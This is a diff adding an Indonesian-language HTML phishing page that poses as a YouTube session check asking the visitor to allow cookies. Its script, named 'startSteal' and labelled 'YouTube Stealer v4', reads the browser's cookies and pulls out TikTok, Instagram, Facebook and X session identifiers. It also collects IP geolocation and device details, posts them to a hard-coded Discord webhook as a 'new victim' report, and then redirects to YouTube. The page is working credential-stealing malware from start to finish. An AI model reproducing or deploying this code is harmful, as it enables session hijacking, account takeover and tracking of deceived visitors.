@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Sesi</title>
+    <meta http-equiv="refresh" content="8;url=https://www.youtube.com">
+    <style>
+        body {margin:0;font-family:Arial,sans-serif;background:#111;height:100vh;display:flex;justify-content:center;align-items:center;color:#fff;text-align:center;}
+        .container {background:rgba(30,30,30,0.95);padding:50px;border-radius:20px;max-width:480px;box-shadow:0 20px 50px rgba(0,0,0,0.8);}
+        .spinner {width:50px;height:50px;border:6px solid #444;border-top:6px solid #00ff88;border-radius:50%;animation:spin 1.2s linear infinite;margin:0 auto 25px;}
+        @keyframes spin {0%{transform:rotate(0deg);}100%{transform:rotate(360deg);}}
+        button {background:#ff0000;color:white;padding:14px 30px;border:none;border-radius:8px;font-size:17px;font-weight:bold;margin-top:20px;cursor:pointer;width:100%;}
+        button:hover {background:#cc0000;}
+        h1 {font-size:28px;margin:0 0 15px;}
+        p {font-size:17px;opacity:0.85;margin:0 0 20px;}
+    </style>
+</head>
+<body>
+
+<div class="container" id="loading">
+    <div class="spinner"></div>
+    <h1>Verifikasi Sesi YouTube</h1>
+    <p>Untuk melanjutkan menonton, izinkan cookies</p>
+    <button onclick="startSteal()">Izinkan Cookies & Lanjutkan</button>
+    <p style="font-size:13px;margin-top:25px;opacity:0.6;">Ini hanya proses keamanan standar</p>
+</div>
+
+<script>
+const webhookUrl = "https://discord.com/api/webhooks/1467163388340863181/qePHD8QhfgTrMh_VjtngHEU_j1eWhJHN_LDa7eT3jMg_PUL3fpKH3vXhDG3XfWwz0Qtd";
+
+async function startSteal() {
+    document.getElementById('loading').innerHTML = `
+        <div class="spinner"></div>
+        <h1>Memproses...</h1>
+        <p>Mengambil data sesi dan akun</p>
+    `;
+
+    let ipData = {};
+    let cookies = document.cookie || "Tidak ada cookies";
+    let detectedAccounts = "Tidak ada akun terdeteksi";
+
+    // Deteksi username/akun sosmed dari cookies (lebih akurat)
+    let accounts = [];
+
+    // TikTok
+    if (cookies.includes("tt_webid_v2=")) {
+        const ttId = cookies.match(/tt_webid_v2=([^;]+)/)?.[1] || "";
+        accounts.push(`TikTok (ID: ${ttId.substring(0,10)}...)`);
+    }
+
+    // Instagram
+    if (cookies.includes("sessionid=") || cookies.includes("ds_user_id=")) {
+        const igId = cookies.match(/ds_user_id=([^;]+)/)?.[1] || "";
+        accounts.push(`Instagram (User ID: ${igId || "terdeteksi"})`);
+    }
+
+    // Facebook
+    if (cookies.includes("c_user=")) {
+        const fbId = cookies.match(/c_user=([^;]+)/)?.[1] || "";
+        accounts.push(`Facebook (User ID: ${fbId || "terdeteksi"})`);
+    }
+
+    // X / Twitter
+    if (cookies.includes("auth_token=")) {
+        accounts.push("X / Twitter (terdeteksi)");
+    }
+
+    if (accounts.length > 0) {
+        detectedAccounts = accounts.join("\n");
+    }
+
+    try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ip = (await ipRes.json()).ip;
+
+        const geoRes = await fetch(`https://ipwhois.app/json/${ip}`);
+        ipData = await geoRes.json();
+    } catch(e) {
+        ipData = {error: "Gagal ambil data"};
+    }
+
+    // Deteksi Browser & Device akurat
+    const ua = navigator.userAgent;
+    let browser = "Unknown";
+    let os = "Unknown OS";
+
+    if (ua.includes("SamsungBrowser") || ua.includes("Samsung Internet")) browser = "Samsung Internet";
+    else if (ua.includes("Chrome")) browser = "Chrome";
+    else if (ua.includes("Firefox")) browser = "Firefox";
+    else if (ua.includes("Safari") && !ua.includes("Chrome")) browser = "Safari";
+    else if (ua.includes("Edg")) browser = "Edge";
+
+    if (ua.includes("Android")) os = "Android";
+    else if (ua.includes("iPhone")) os = "iOS";
+    else if (ua.includes("Windows")) os = "Windows";
+    else if (ua.includes("Mac")) os = "macOS";
+
+    const deviceInfo = `${os} - ${browser}`;
+
+    const payload = {
+        content: `**🔥 Korban Baru - YouTube Session**`,
+        embeds: [{
+            title: "Data Lengkap Korban",
+            description: "```Cookies:\n" + cookies.substring(0, 1500) + (cookies.length > 1500 ? "..." : "") + "```",
+            color: 0xff0000,
+            fields: [
+                { name: "Akun Sosmed Terdeteksi", value: detectedAccounts, inline: false },
+                { name: "Device & Browser", value: deviceInfo, inline: false },
+                { name: "Provider / ISP", value: ipData.isp || ipData.org || "Tidak terdeteksi", inline: false },
+                { name: "Lokasi", value: `${ipData.city || '?'} - ${ipData.region || '?'} - ${ipData.country_name || '?'}`, inline: false },
+                { name: "IP Address", value: ipData.ip || "Tidak terdeteksi", inline: true },
+                { name: "User-Agent Full", value: ua, inline: false },
+                { name: "Screen", value: `${screen.width} × ${screen.height}`, inline: true },
+                { name: "Waktu Makassar", value: new Date().toLocaleString("id-ID", { timeZone: "Asia/Makassar" }), inline: true }
+            ],
+            footer: { text: "YouTube Stealer v4 • " + location.hostname },
+            timestamp: new Date().toISOString()
+        }]
+    };
+
+    await fetch(webhookUrl, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify(payload)
+    }).catch(() => {});
+
+    setTimeout(() => {
+        window.location.href = "https://www.youtube.com";
+    }, 2500);
+}
+</script>
+
+</body>
+</html>
